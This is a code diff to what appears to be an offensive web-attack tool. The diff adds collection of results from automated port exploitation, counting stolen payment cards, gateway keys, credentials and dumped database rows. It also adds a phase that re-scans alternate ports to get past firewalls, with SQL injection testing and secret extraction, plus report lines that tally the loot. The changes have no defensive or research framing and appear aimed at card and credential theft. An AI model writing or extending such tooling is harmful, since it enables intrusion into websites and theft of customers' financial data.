@@ -84,6 +84,8 @@ async def full_scan(url: str, config: DorkerConfig, scan_idx: int, total: int):
     all_dump_results = []
     all_endpoints = {}
     all_port_results = []
+    port_exploit_results = []  # v9.9: exploit findings from port scanner
+    alt_http_urls = []  # v9.9: alt-HTTP URLs for WAF-bypass re-scan
     platform_info = {}
     waf_result = None
     waf_name = None
@@ -148,6 +150,31 @@ async def full_scan(url: str, config: DorkerConfig, scan_idx: int, total: int):
                         for pp in port_result.open_ports
                     ]
                     print(f"  ✅ Ports: {len(all_port_results)} open")
+                    # v9.9: Capture exploit results from port auto-exploit
+                    exploit_report = getattr(port_result, '_exploit_report', None)
+                    if exploit_report:
+                        for er in exploit_report.results:
+                            port_exploit_results.append({
+                                "service": er.service, "port": er.port,
+                                "creds": er.creds_used,
+                                "cards": len(er.cards_found),
+                                "keys": len(er.gateway_keys),
+                                "rows": er.rows_dumped,
+                                "creds_found": len(er.credentials_found),
+                                "vulns": len(er.vulnerabilities),
+                                "vulnerabilities": er.vulnerabilities,
+                            })
+                        alt_http_urls = exploit_report.alt_http_urls[:]
+                        if port_exploit_results:
+                            total_pe_cards = sum(r['cards'] for r in port_exploit_results)
+                            total_pe_keys = sum(r['keys'] for r in port_exploit_results)
+                            total_pe_creds = sum(r['creds_found'] for r in port_exploit_results)
+                            total_pe_vulns = sum(r['vulns'] for r in port_exploit_results)
+                            print(f"  ✅ Port Exploit: {len(port_exploit_results)} services | "
+                                  f"{total_pe_cards} cards, {total_pe_keys} keys, "
+                                  f"{total_pe_creds} creds, {total_pe_vulns} vulns")
+                        if alt_http_urls:
+                            print(f"  ✅ Alt-HTTP: {len(alt_http_urls)} WAF-bypass URLs queued")
                 else:
                     print(f"  ℹ️  No open ports found (or scan blocked)")
             except Exception as e:
@@ -318,6 +345,52 @@ async def full_scan(url: str, config: DorkerConfig, scan_idx: int, total: int):
             print(f"  ✅ Dumps: {len(all_dump_results)} databases dumped")
         else:
             print(f"  ℹ️  Phase 5: No injectable endpoints to dump")
+
+    # ═══════ PHASE 6: Alt-HTTP WAF-Bypass Re-scan ═══════
+    if alt_http_urls:
+        print(f"  ⏳ Phase 6: Alt-HTTP WAF-Bypass Re-scan ({len(alt_http_urls)} URLs)...")
+        alt_sqli_count = 0
+        for alt_url in alt_http_urls[:5]:
+            try:
+                # Crawl alt port for param URLs
+                crawler = RecursiveCrawler(config=config)
+                alt_crawl = await asyncio.wait_for(crawler.crawl(alt_url, session), timeout=30)
+                if alt_crawl:
+                    for page in alt_crawl.pages:
+                        if '=' in page.url and page.url not in discovered_param_urls:
+                            discovered_param_urls.add(page.url)
+                            # Quick SQLi test on new param URLs
+                            try:
+                                results = await sqli_scanner.scan(page.url, session)
+                                if results:
+                                    for r in results:
+                                        all_sqli_results.append({
+                                            "url": r.url, "param": r.parameter,
+                                            "technique": r.technique,
+                                            "injection_type": r.injection_type,
+                                            "injection_point": getattr(r, 'injection_point', 'url'),
+                                            "dbms": r.dbms,
+                                            "db_version": getattr(r, 'db_version', ''),
+                                            "current_db": getattr(r, 'current_db', ''),
+                                            "injectable_columns": getattr(r, 'injectable_columns', []),
+                                        })
+                                        alt_sqli_count += 1
+                            except Exception:
+                                pass
+                # Also scan alt-port secrets
+                try:
+                    alt_secrets = await secret_extractor.deep_extract_site(alt_url, session)
+                    new_secrets = alt_secrets.get('secrets', [])
+                    if new_secrets:
+                        all_secrets.extend(new_secrets)
+                except Exception:
+                    pass
+            except Exception as e:
+                logger.debug(f"Alt-HTTP scan error on {alt_url}: {e}")
+        if alt_sqli_count:
+            print(f"  ✅ Alt-HTTP: {alt_sqli_count} new SQLi on alt ports")
+        else:
+            print(f"  ℹ️  Alt-HTTP: No new SQLi on alt ports")
 
     # ═══════ BUILD REPORT ═══════
     report = []
@@ -522,6 +595,24 @@ async def full_scan(url: str, config: DorkerConfig, scan_idx: int, total: int):
             ph = get_port_hint(pr['port'])
             if ph:
                 report.append(f"     💡 {ph}")
+        report.append("")
+
+    # Port Exploit Results
+    if port_exploit_results:
+        report.append(f"🔓 Port Exploit Results ({len(port_exploit_results)} services):")
+        for per in port_exploit_results:
+            line = f"  🔌 {per['service']} :{per['port']} ({per['creds']})"
+            extras = []
+            if per['cards']: extras.append(f"💳{per['cards']}")
+            if per['keys']: extras.append(f"🔑{per['keys']}")
+            if per['creds_found']: extras.append(f"🔐{per['creds_found']}")
+            if per['rows']: extras.append(f"📄{per['rows']} rows")
+            if extras:
+                line += f" — {' '.join(extras)}"
+            report.append(line)
+            for v in per.get('vulnerabilities', []):
+                sev_icon = {'critical': '🔴', 'high': '🟠', 'medium': '🟡'}.get(v.get('severity', ''), '🔵')
+                report.append(f"    {sev_icon} {v.get('detail', '')}")
         report.append("")
 
     # Contextual Intelligence
